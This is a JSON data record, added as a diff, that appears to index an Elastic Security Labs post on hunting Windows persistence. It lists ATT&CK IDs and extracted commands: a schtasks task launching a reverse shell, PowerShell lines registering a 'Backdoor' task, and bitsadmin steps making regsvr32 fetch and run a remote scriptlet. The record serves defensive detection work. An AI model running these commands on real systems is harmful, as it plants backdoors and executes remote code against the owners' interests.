@@ -1,0 +1,88 @@
+{
+ "id": "2022-06-21-elastic-labs-adversary-tradecraft-101-hunting-for-persistence-using-elastic",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Adversary tradecraft 101: Hunting for persistence using Elastic Security (Part 2)",
+ "url": "https://www.elastic.co/security-labs/blog/hunting-for-persistence-using-elastic-security-part-2",
+ "published": "2022-06-21",
+ "summary": "Learn how Elastic Endpoint Security and Elastic SIEM can be used to hunt for and detect malicious persistence techniques at scale.",
+ "techniques": [
+  "T1084",
+  "T1053",
+  "T1197"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "EQL",
+   "title": "Hunting for scheduled tasks",
+   "tables": []
+  },
+  {
+   "language": "EQL",
+   "title": "Hunting for malicious BITS jobs",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /sc minute /mo 1 /tn \"Reverse shell\" /tr C:\\some\\directory\\revshell.exe /create /sc minute /mo 1 /tn \"Reverse shell\" /tr C:\\some\\directory\\revshell.exe",
+   "program": "schtasks.exe",
+   "section": "Persistence via scheduled tasks (T1053)"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "PS C:\\> $A = New-ScheduledTaskAction -Execute \"cmd.exe\" -Argument \"/c C:\\Windows\\Temp\\backdoor.exe\"",
+   "section": "Persistence via scheduled tasks (T1053)"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "PS C:\\> $T = New-ScheduledTaskTrigger -Daily -At 9am",
+   "section": "Persistence via scheduled tasks (T1053)"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "PS C:\\> $D = New-ScheduledTask -Action $A -Trigger $T",
+   "section": "Persistence via scheduled tasks (T1053)"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "PS C:\\> Register-ScheduledTask Backdoor -InputObject $D",
+   "section": "Persistence via scheduled tasks (T1053)"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bitsadmin /create backdoor",
+   "program": "bitsadmin.exe",
+   "section": "Persistence via BITS jobs (T1197)"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bitsadmin /addfile backdoor %comspec% %temp%\\cmd.exe",
+   "program": "bitsadmin.exe",
+   "section": "Persistence via BITS jobs (T1197)"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bitsadmin.exe /SetNotifyCmdLine backdoor regsvr32.exe \"/u /s /i:https://raw.githubusercontent.com/3gstudent/SCTPersistence/master/calc.sct scrobj.dll\"",
+   "program": "bitsadmin.exe",
+   "section": "Persistence via BITS jobs (T1197)"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bitsadmin /Resume backdoor",
+   "program": "bitsadmin.exe",
+   "section": "Persistence via BITS jobs (T1197)"
+  }
+ ]
+}
